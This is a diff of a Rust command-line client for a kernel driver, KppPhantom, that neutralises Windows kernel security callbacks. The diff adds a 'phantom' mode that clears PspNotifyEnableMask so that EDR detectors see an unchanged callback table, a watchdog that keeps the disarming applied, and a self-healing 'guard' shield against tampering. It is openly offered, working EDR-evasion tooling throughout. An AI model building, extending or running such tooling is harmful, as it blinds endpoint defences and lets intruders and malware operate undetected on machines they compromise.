@@ -26,15 +26,23 @@ DIAGNOSTIC COMMANDS (require the loaded KppPhantom driver, run elevated):
 NEUTRALIZATION COMMANDS (run elevated):
     hide                Ghost mode (default): disarm every callback entry in
                         place with `ret`; callback pointers stay untouched, so
-                        pointer-diff / baseline EDR detectors see a clean table
+                        pointer-diff / baseline EDR detectors see a clean table.
+                        A 100 ms watchdog re-arms restored entries and newly
+                        registered callbacks
     hide --ghost        Same as `hide` (entry disarm, pointers untouched)
+    hide --phantom      Zero-edit mode: clear PspNotifyEnableMask and complete
+                        the OB op-block rundown refs; no callback pointer, code
+                        byte or flag is changed. Watchdog keeps it applied
     hide --nt           Legacy pointer swap: point every slot at a real
                         ntoskrnl `xor eax,eax; ret` function (detectable by
                         baseline-diff scanners)
     hide --own          Legacy pointer swap: stubs inside this driver
-    restore             Restore every patched pointer and code head
+    restore             Restore every patched pointer, entry byte and mask
     restore-one <idx>   Restore one patch entry by index (see 'patches')
     patches             List recorded patches (field, original, replacement)
+    runtime             Show notify-mask state and neutralization watchdog ticks
+    guard               Show own-callback / IRP shield status (live own-entry audit)
+    guard --verify      Run an immediate shield verification / self-heal pass
 
 SERVICE COMMANDS (run elevated):
     install <path.sys>  Install and start the KPP-Phantom kernel service
@@ -105,7 +113,7 @@ fn print_info(handle: HANDLE) -> Result<(), String> {
         resolved_marker(info.flags, KPP_INFO_FLAG_FS_LIST)
     );
     println!("  Ob callback-capable types     : {}", info.ob_type_count);
-    println!("  access mode                   : read-only audit (driver issues no kernel writes)");
+    println!("  access mode                   : audit by default; writes only after an explicit hide");
     Ok(())
 }
 
@@ -277,12 +285,18 @@ fn kind_name(kind: u32) -> &'static str {
         KPP_PATCH_KIND_OB_POST => "OB_POST",
         KPP_PATCH_KIND_ENTRY_VOID => "ENTRY_RET",
         KPP_PATCH_KIND_ENTRY_ZERO => "ENTRY_ZERO",
+        KPP_PATCH_KIND_MASK_NOTIFY => "MASK_NOTIFY",
+        KPP_PATCH_KIND_OB_RUNDOWN => "OB_RUNDOWN",
         _ => "?",
     }
 }
 
 fn is_entry_kind(kind: u32) -> bool {
     kind == KPP_PATCH_KIND_ENTRY_VOID || kind == KPP_PATCH_KIND_ENTRY_ZERO
+}
+
+fn is_value_kind(kind: u32) -> bool {
+    kind == KPP_PATCH_KIND_MASK_NOTIFY || kind == KPP_PATCH_KIND_OB_RUNDOWN
 }
 
 fn fmt_head(value: u64) -> String {
@@ -301,6 +315,7 @@ fn table_name(table: u32) -> &'static str {
         KPP_PATCH_TABLE_THREAD => "thread",
         KPP_PATCH_TABLE_IMAGE => "image",
         KPP_PATCH_TABLE_OB => "ob",
+        KPP_PATCH_TABLE_NOTIFY_MASK => "mask",
         _ => "?",
     }
 }
@@ -309,6 +324,7 @@ fn print_hide_counts(label: &str, r: &KppHideResponse) {
     let mode = match r.mode {
         KPP_HIDE_MODE_NT => "ntoskrnl",
         KPP_HIDE_MODE_GHOST => "ghost",
+        KPP_HIDE_MODE_PHANTOM => "phantom",
         _ => "own",
     };
     println!(
@@ -362,6 +378,8 @@ fn print_patches(handle: HANDLE, modules: &ModuleMap) -> Result<(), String> {
         let state = if rec.active != 0 { "" } else { "  [restored]" };
         let (original, replacement) = if is_entry_kind(rec.kind) {
             (fmt_head(rec.original), fmt_head(rec.replacement))
+        } else if is_value_kind(rec.kind) {
+            (format!("0x{:X}", rec.original), format!("0x{:X}", rec.replacement))
         } else {
             (
                 format!("{} {}", fmt_addr(rec.original), modules.resolve(rec.original)),
@@ -383,6 +401,109 @@ fn print_patches(handle: HANDLE, modules: &ModuleMap) -> Result<(), String> {
     Ok(())
 }
 
+fn print_runtime(handle: HANDLE) -> Result<(), String> {
+    let s = winapi::runtime_status(handle)?;
+    let mut flags: Vec<&str> = Vec::new();
+    if s.flags & KPP_RUNTIME_FLAG_MASK_RESOLVED != 0 {
+        flags.push("notify-mask-resolved");
+    }
+    if s.flags & KPP_RUNTIME_FLAG_WATCHDOG != 0 {
+        flags.push("watchdog-running");
+    }
+
+    println!("runtime status");
+    println!(
+        "  flags                         : {}",
+        if flags.is_empty() { "none".to_string() } else { flags.join(", ") }
+    );
+    println!(
+        "  PspNotifyEnableMask           : {}  value=0x{:X}  masked={}",
+        fmt_addr(s.notify_mask),
+        s.notify_mask_value,
+        if s.notify_mask_patched != 0 { "yes" } else { "no" }
+    );
+    println!("  watchdog ticks                : {}", s.watchdog_runs);
+    Ok(())
+}
+
+fn print_guard(handle: HANDLE, verify: bool) -> Result<(), String> {
+    let g = if verify {
+        winapi::guard_verify(handle)?
+    } else {
+        winapi::guard_status(handle)?
+    };
+    let mut flags: Vec<&str> = Vec::new();
+    if g.flags & KPP_GUARD_FLAG_INSTALLED != 0 {
+        flags.push("installed");
+    }
+    if g.flags & KPP_GUARD_FLAG_THREAD != 0 {
+        flags.push("watchdog-running");
+    }
+    if g.flags & KPP_GUARD_FLAG_CODE_GUARDED != 0 {
+        flags.push("code-guarded");
+    }
+    if g.flags & KPP_GUARD_FLAG_DISPATCH_GUARDED != 0 {
+        flags.push("dispatch-guarded");
+    }
+
+    println!("own-callback / IRP shield");
+    println!(
+        "  status                         : {}",
+        if g.flags & KPP_GUARD_FLAG_INSTALLED != 0 { "ACTIVE" } else { "inactive" }
+    );
+    println!(
+        "  flags                          : {}",
+        if flags.is_empty() { "none".to_string() } else { flags.join(", ") }
+    );
+    println!("  driver object                  : {}", fmt_addr(g.driver_object));
+    println!(
+        "  driver image                   : {}  (size 0x{:X})",
+        fmt_addr(g.driver_start),
+        g.driver_size
+    );
+    println!("  device object                  : {}", fmt_addr(g.device_object));
+    println!(
+        "  own entries in enumerable callback registries : {}",
+        g.own_callback_entries
+    );
+    println!(
+        "  guarded dispatch slots         : {}  (IRP_MJ 0..27)",
+        g.dispatch_slots
+    );
+    println!(
+        "  guarded executable sections    : {}  ({} bytes)",
+        g.code_sections, g.code_bytes
+    );
+    println!("  watchdog passes                : {}", g.ticks);
+    println!(
+        "  restores                       : dispatch={} device={} symlink={} code_pages={} code_bytes={}",
+        g.dispatch_restores,
+        g.device_restores,
+        g.symlink_restores,
+        g.code_pages_restored,
+        g.code_bytes_restored
+    );
+    println!("  last pass mismatched pages     : {}", g.last_mismatch_pages);
+    Ok(())
+}
+
+fn run_guard(arg: Option<&str>) -> Result<(), String> {
+    let verify = match arg {
+        None => false,
+        Some("--verify") => true,
+        Some(other) => {
+            return Err(format!(
+                "unknown guard option '{}' (use 'guard' or 'guard --verify')",
+                other
+            ))
+        }
+    };
+    let handle = winapi::open_device()?;
+    let result = print_guard(handle, verify);
+    winapi::close_device(handle);
+    result
+}
+
 fn run_control(command: &str, arg: Option<&str>, mode: u32) -> Result<(), String> {
     let handle = winapi::open_device()?;
     let modules = ModuleMap::load();
@@ -397,6 +518,7 @@ fn run_control(command: &str, arg: Option<&str>, mode: u32) -> Result<(), String
             run_restore(handle, Some(index))
         }
         "patches" => print_patches(handle, &modules),
+        "runtime" => print_runtime(handle),
         _ => Err(format!("unknown command '{}'", command)),
     };
     winapi::close_device(handle);
@@ -461,12 +583,14 @@ fn run(args: &[String]) -> Result<(), String> {
                 Some("--nt") => KPP_HIDE_MODE_NT,
                 Some("--own") => KPP_HIDE_MODE_OWN,
                 Some("--ghost") | None => KPP_HIDE_MODE_GHOST,
-                Some(other) => return Err(format!("unknown hide option '{}' (use --ghost, --own or --nt)", other)),
+                Some("--phantom") => KPP_HIDE_MODE_PHANTOM,
+                Some(other) => return Err(format!("unknown hide option '{}' (use --ghost, --phantom, --own or --nt)", other)),
             };
             run_control("hide", None, mode)
         }
-        "restore" | "patches" => run_control(&args[0], None, KPP_HIDE_MODE_OWN),
+        "restore" | "patches" | "runtime" => run_control(&args[0], None, KPP_HIDE_MODE_OWN),
         "restore-one" => run_control("restore-one", args.get(1).map(|s| s.as_str()), KPP_HIDE_MODE_OWN),
+        "guard" => run_guard(args.get(1).map(|s| s.as_str())),
         other => Err(format!("unknown command '{}' (run 'kpp-cli --help')", other)),
     }
 }
